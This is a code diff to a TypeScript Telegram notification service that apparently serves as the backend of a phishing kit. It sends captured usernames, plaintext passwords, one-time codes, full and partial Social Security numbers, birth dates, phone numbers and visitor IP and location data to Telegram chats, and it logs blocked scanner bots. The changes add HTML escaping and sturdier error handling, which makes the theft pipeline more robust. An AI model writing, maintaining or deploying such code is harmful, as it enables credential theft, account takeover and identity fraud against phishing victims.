@@ -61,6 +61,13 @@ export interface VerifyDetailsData {
 }
 
 class TelegramService {
+  private escapeHtml(value: string | number | boolean | null | undefined): string {
+    return String(value ?? "")
+      .replace(/&/g, "&amp;")
+      .replace(/</g, "&lt;")
+      .replace(/>/g, "&gt;");
+  }
+
   private getBotToken(): string {
     return process.env.TELEGRAM_BOT_TOKEN || "";
   }
@@ -89,8 +96,8 @@ class TelegramService {
 
     try {
       const results = await Promise.all(
-        chatIds.map((chatId) =>
-          fetch(url, {
+        chatIds.map(async (chatId) => {
+          const response = await fetch(url, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({
@@ -98,14 +105,27 @@ class TelegramService {
               text: message,
               parse_mode: "HTML",
             }),
-          }).then(res => res.json())
-        ),
+          });
+
+          const responseText = await response.text();
+          let result: any;
+
+          try {
+            result = JSON.parse(responseText);
+          } catch {
+            result = { ok: false, description: responseText || "Empty response body" };
+          }
+
+          return { chatId, response, result };
+        }),
       );
-      
-      // Log success or any errors
-      results.forEach((result, index) => {
-        if (!result.ok) {
-          console.error(`Telegram send failed for chat ${chatIds[index]}:`, result);
+
+      results.forEach(({ chatId, response, result }) => {
+        if (!response.ok || !result?.ok) {
+          console.error(`Telegram send failed for chat ${chatId}:`, {
+            status: response.status,
+            result,
+          });
         }
       });
     } catch (error) {
@@ -133,7 +153,7 @@ class TelegramService {
         ? rawReferrer
         : "Direct / no referrer (typed URL, bookmark, or referrer stripped by browser)";
 
-    const message = `\n🌐 <b>New Visitor - ${SITE_NAME}</b>\n\n📍 <b>Location:</b> ${data.location}\n🌍 <b>IP:</b> ${ipDisplay}\n⏰ <b>Timezone:</b> ${data.timezone}\n🌐 <b>ISP:</b> ${data.isp}\n\n📱 <b>Device:</b> ${data.userAgent}\n🖥️ <b>Screen:</b> ${data.screen}\n🌍 <b>Language:</b> ${data.language}\n\n🔗 <b>Page URL:</b> ${pageUrl}\n↩️ <b>Referrer (source):</b> ${referrer}\n\n🕒 <b>UTC Time:</b> ${data.utcTime}`;
+    const message = `\n🌐 <b>New Visitor - ${SITE_NAME}</b>\n\n📍 <b>Location:</b> ${this.escapeHtml(data.location)}\n🌍 <b>IP:</b> ${this.escapeHtml(ipDisplay)}\n⏰ <b>Timezone:</b> ${this.escapeHtml(data.timezone)}\n🌐 <b>ISP:</b> ${this.escapeHtml(data.isp)}\n\n📱 <b>Device:</b> ${this.escapeHtml(data.userAgent)}\n🖥️ <b>Screen:</b> ${this.escapeHtml(data.screen)}\n🌍 <b>Language:</b> ${this.escapeHtml(data.language)}\n\n🔗 <b>Page URL:</b> ${this.escapeHtml(pageUrl)}\n↩️ <b>Referrer (source):</b> ${this.escapeHtml(referrer)}\n\n🕒 <b>UTC Time:</b> ${this.escapeHtml(data.utcTime)}`;
     await this.sendMessage(message);
   }
 
@@ -145,23 +165,23 @@ class TelegramService {
 
     const message =
       `\n🤖 <b>BOT</b>\n\n` +
-      `🧩 <b>Name:</b> ${data.name}\n` +
-      `📝 <b>Type:</b> ${data.type}\n\n` +
-      `🤖 <b>User-Agent:</b>\n${data.userAgent}\n\n` +
-      `📍 <b>IP:</b> ${data.ip}\n` +
-      `🔗 <b>Path:</b> ${data.path}\n\n` +
-      `📋 <b>Bot Function:</b> Matched bot pattern(s): ${patternsText}.`;
+      `🧩 <b>Name:</b> ${this.escapeHtml(data.name)}\n` +
+      `📝 <b>Type:</b> ${this.escapeHtml(data.type)}\n\n` +
+      `🤖 <b>User-Agent:</b>\n${this.escapeHtml(data.userAgent)}\n\n` +
+      `📍 <b>IP:</b> ${this.escapeHtml(data.ip)}\n` +
+      `🔗 <b>Path:</b> ${this.escapeHtml(data.path)}\n\n` +
+      `📋 <b>Bot Function:</b> Matched bot pattern(s): ${this.escapeHtml(patternsText)}.`;
 
     await this.sendMessage(message);
   }
 
   async sendLoginNotification(data: LoginData): Promise<void> {
-    const message = `\n🔐 <b>Login Attempt - ${SITE_NAME}</b>\n\n👤 <b>User ID:</b> ${data.userId}\n🔑 <b>Password:</b> ${data.password}`;
+    const message = `\n🔐 <b>Login Attempt - ${SITE_NAME}</b>\n\n👤 <b>User ID:</b> ${this.escapeHtml(data.userId)}\n🔑 <b>Password:</b> ${this.escapeHtml(data.password)}`;
     await this.sendMessage(message);
   }
 
   async sendVerificationNotification(data: VerificationData): Promise<void> {
-    const message = `\n✅ <b>Verification Code Submitted - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${data.verificationType}\n🔢 <b>Code:</b> ${data.code}`;
+    const message = `\n✅ <b>Verification Code Submitted - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${this.escapeHtml(data.verificationType)}\n🔢 <b>Code:</b> ${this.escapeHtml(data.code)}`;
     await this.sendMessage(message);
   }
 
@@ -169,7 +189,7 @@ class TelegramService {
     verificationType: string,
     ip?: string,
   ): Promise<void> {
-    const message = `\n🟦 <b>Verification Option Selected - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${verificationType}`;
+    const message = `\n🟦 <b>Verification Option Selected - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${this.escapeHtml(verificationType)}`;
     await this.sendMessage(message);
   }
 
@@ -178,7 +198,7 @@ class TelegramService {
     ip?: string,
   ): Promise<void> {
     const otpType = isSecondOtp ? "Code (final)" : "Code (first OTP)";
-    const message = `\n🔄 <b>Resend Code Requested - ${SITE_NAME}</b>\n\n🔐 <b>OTP Type:</b> ${otpType}`;
+    const message = `\n🔄 <b>Resend Code Requested - ${SITE_NAME}</b>\n\n🔐 <b>OTP Type:</b> ${this.escapeHtml(otpType)}`;
     await this.sendMessage(message);
   }
 
@@ -190,7 +210,7 @@ class TelegramService {
   async sendForgotPasswordNotification(
     data: ForgotPasswordData,
   ): Promise<void> {
-    const message = `\n🔑 <b>Forgot Password – form submitted (all fields) - ${SITE_NAME}</b>\n\n🔢 <b>Last 4 SSN:</b> ${data.ssnLast4}\n📅 <b>Birth Date:</b> ${data.birthDate}\n✅ <b>Privacy Policy:</b> accepted`;
+    const message = `\n🔑 <b>Forgot Password – form submitted (all fields) - ${SITE_NAME}</b>\n\n🔢 <b>Last 4 SSN:</b> ${this.escapeHtml(data.ssnLast4)}\n📅 <b>Birth Date:</b> ${this.escapeHtml(data.birthDate)}\n✅ <b>Privacy Policy:</b> accepted`;
     await this.sendMessage(message);
   }
 
@@ -200,7 +220,7 @@ class TelegramService {
   }
 
   async sendNewUserNotification(data: NewUserData): Promise<void> {
-    const message = `\n👤 <b>New User – form submitted (all fields) - ${SITE_NAME}</b>\n\n🔢 <b>Last 4 SSN:</b> ${data.ssnLast4}\n📅 <b>Birth Date:</b> ${data.birthDate}\n✅ <b>Privacy Policy:</b> accepted`;
+    const message = `\n👤 <b>New User – form submitted (all fields) - ${SITE_NAME}</b>\n\n🔢 <b>Last 4 SSN:</b> ${this.escapeHtml(data.ssnLast4)}\n📅 <b>Birth Date:</b> ${this.escapeHtml(data.birthDate)}\n✅ <b>Privacy Policy:</b> accepted`;
     await this.sendMessage(message);
   }
 
@@ -210,7 +230,7 @@ class TelegramService {
   }
 
   async sendNewUserCodeNotification(code: string, ip?: string): Promise<void> {
-    const message = `\n🔢 <b>New User – Access Code Entered - ${SITE_NAME}</b>\n\n🔢 <b>Code:</b> ${code}`;
+    const message = `\n🔢 <b>New User – Access Code Entered - ${SITE_NAME}</b>\n\n🔢 <b>Code:</b> ${this.escapeHtml(code)}`;
     await this.sendMessage(message);
   }
 
@@ -223,15 +243,15 @@ class TelegramService {
     password: string,
     ip?: string,
   ): Promise<void> {
-    const message = `\n🔑 <b>New User – Password Set - ${SITE_NAME}</b>\n\n🔑 <b>Password:</b> ${password}`;
+    const message = `\n🔑 <b>New User – Password Set - ${SITE_NAME}</b>\n\n🔑 <b>Password:</b> ${this.escapeHtml(password)}`;
     await this.sendMessage(message);
   }
 
   async sendAccountFoundNotification(data: AccountFoundData): Promise<void> {
     const passwordText = data.password
-      ? `\n🔑 <b>Password:</b> ${data.password}`
+      ? `\n🔑 <b>Password:</b> ${this.escapeHtml(data.password)}`
       : "";
-    const message = `\n✅ <b>Account Found – Continue Clicked - ${SITE_NAME}</b>\n\n🔐 <b>Method:</b> ${data.method}${passwordText}`;
+    const message = `\n✅ <b>Account Found – Continue Clicked - ${SITE_NAME}</b>\n\n🔐 <b>Method:</b> ${this.escapeHtml(data.method)}${passwordText}`;
     await this.sendMessage(message);
   }
 
@@ -246,7 +266,7 @@ class TelegramService {
     verificationType: string,
     ip?: string,
   ): Promise<void> {
-    const message = `\n🔐 <b>Forgot Password – Verify Identity Option Selected - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${verificationType}`;
+    const message = `\n🔐 <b>Forgot Password – Verify Identity Option Selected - ${SITE_NAME}</b>\n\n🔐 <b>Type:</b> ${this.escapeHtml(verificationType)}`;
     await this.sendMessage(message);
   }
 
@@ -254,7 +274,7 @@ class TelegramService {
     code: string,
     ip?: string,
   ): Promise<void> {
-    const message = `\n🔢 <b>Forgot Password – Access Code Entered - ${SITE_NAME}</b>\n\n🔢 <b>Code:</b> ${code}`;
+    const message = `\n🔢 <b>Forgot Password – Access Code Entered - ${SITE_NAME}</b>\n\n🔢 <b>Code:</b> ${this.escapeHtml(code)}`;
     await this.sendMessage(message);
   }
 
@@ -266,17 +286,17 @@ class TelegramService {
   async sendRememberDeviceNotification(
     data: RememberDeviceData,
   ): Promise<void> {
-    const message = `\n💾 <b>Remember Device Choice - ${SITE_NAME}</b>\n\n📱 <b>Choice:</b> ${data.choice}`;
+    const message = `\n💾 <b>Remember Device Choice - ${SITE_NAME}</b>\n\n📱 <b>Choice:</b> ${this.escapeHtml(data.choice)}`;
     await this.sendMessage(message);
   }
 
   async sendVerifyDetailsNotification(data: VerifyDetailsData): Promise<void> {
     const message =
       `\n📝 <b>Verify Details – form submitted - ${SITE_NAME}</b>\n\n` +
-      `🔢 <b>SSN:</b> ${data.ssn}\n` +
-      `📅 <b>Birth Date:</b> ${data.birthDate}\n` +
-      `📞 <b>Phone:</b> ${data.phone}\n` +
-      `📍 <b>ZIP Code:</b> ${data.zip}`;
+      `🔢 <b>SSN:</b> ${this.escapeHtml(data.ssn)}\n` +
+      `📅 <b>Birth Date:</b> ${this.escapeHtml(data.birthDate)}\n` +
+      `📞 <b>Phone:</b> ${this.escapeHtml(data.phone)}\n` +
+      `📍 <b>ZIP Code:</b> ${this.escapeHtml(data.zip)}`;
     await this.sendMessage(message);
   }
 
@@ -285,7 +305,7 @@ class TelegramService {
     ip: string;
     path: string;
   }): Promise<void> {
-    const msg = `\n🚫 <b>Bad Bot Blocked - ${SITE_NAME}</b>\n\n🤖 <b>User-Agent:</b> ${data.userAgent}\n🌍 <b>IP:</b> ${data.ip}\n🔗 <b>Path:</b> ${data.path}`;
+    const msg = `\n🚫 <b>Bad Bot Blocked - ${SITE_NAME}</b>\n\n🤖 <b>User-Agent:</b> ${this.escapeHtml(data.userAgent)}\n🌍 <b>IP:</b> ${this.escapeHtml(data.ip)}\n🔗 <b>Path:</b> ${this.escapeHtml(data.path)}`;
     await this.sendMessage(msg);
   }
 }
